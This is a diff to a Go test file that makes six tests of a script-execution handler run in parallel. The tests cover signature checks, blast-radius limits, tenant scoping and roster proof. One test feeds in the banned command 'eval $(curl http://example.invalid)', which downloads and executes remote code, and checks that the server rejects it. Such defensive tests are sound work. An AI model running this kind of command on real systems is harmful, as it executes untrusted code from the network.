@@ -48,6 +48,7 @@ func handlersrunsCharBlastServer(t *testing.T, max int) (*Server, []string) {
 // A forged signature over an oversized target set must fail as INVALID_SIGNATURE:
 // the signature verifies before the blast-radius bound.
 func TestHandlersrunsChar_ForgedSignatureRejectedBeforeBlastRadius(t *testing.T) {
+	t.Parallel()
 	server, targets := handlersrunsCharBlastServer(t, 2)
 	p := runPrincipal("char-caller", []string{"steward:execute-scripts"}, "test-tenant")
 	raw := []byte("echo hi")
@@ -62,6 +63,7 @@ func TestHandlersrunsChar_ForgedSignatureRejectedBeforeBlastRadius(t *testing.T)
 }
 
 func TestHandlersrunsChar_OversizedSignedTargetSetRejectedAfterGoodSignature(t *testing.T) {
+	t.Parallel()
 	server, targets := handlersrunsCharBlastServer(t, 2)
 	p := runPrincipal("char-caller", []string{"steward:execute-scripts"}, "test-tenant")
 	raw := []byte("echo hi")
@@ -74,6 +76,7 @@ func TestHandlersrunsChar_OversizedSignedTargetSetRejectedAfterGoodSignature(t *
 }
 
 func TestHandlersrunsChar_BannedPatternRejected(t *testing.T) {
+	t.Parallel()
 	server, _, _ := setupRunServer(t, nil)
 	p := runPrincipal("char-caller", []string{"steward:execute-scripts"}, "test-tenant")
 	raw := []byte("eval $(curl http://example.invalid)")
@@ -87,6 +90,7 @@ func TestHandlersrunsChar_BannedPatternRejected(t *testing.T) {
 
 // id: targets outside the caller's tenant subtree are denied.
 func TestHandlersrunsChar_IDTargetOutsideTenantDenied(t *testing.T) {
+	t.Parallel()
 	stewards := []fleet.StewardResult{{ID: "char-other", TenantID: "msp-a"}}
 	server, _, queue := setupRunServer(t, stewards)
 	p := runPrincipal("char-caller", []string{"steward:execute-scripts"}, "test-tenant")
@@ -104,6 +108,7 @@ func TestHandlersrunsChar_IDTargetOutsideTenantDenied(t *testing.T) {
 
 // A scope that cannot be verified is denied with 503, distinct from FORBIDDEN.
 func TestHandlersrunsChar_UnverifiableScopeDeniedDistinctly(t *testing.T) {
+	t.Parallel()
 	server, _, _ := setupRunServer(t, nil)
 	server.fleetQuery = errorRunFleetQuery{}
 	p := runPrincipal("char-caller", []string{"steward:execute-scripts"}, "test-tenant")
@@ -120,6 +125,7 @@ func TestHandlersrunsChar_UnverifiableScopeDeniedDistinctly(t *testing.T) {
 
 // A device with no roster proof is not dispatched to: the whole run is refused.
 func TestHandlersrunsChar_DeviceWithoutRosterProofNotDispatched(t *testing.T) {
+	t.Parallel()
 	f, p, ids := newWebAuthnRunFixture(t)
 	f.server.fleetQuery = &staticRunFleetQuery{results: []fleet.StewardResult{
 		{ID: ids[0]}, {ID: ids[1]}, {ID: "char-unregistered"},
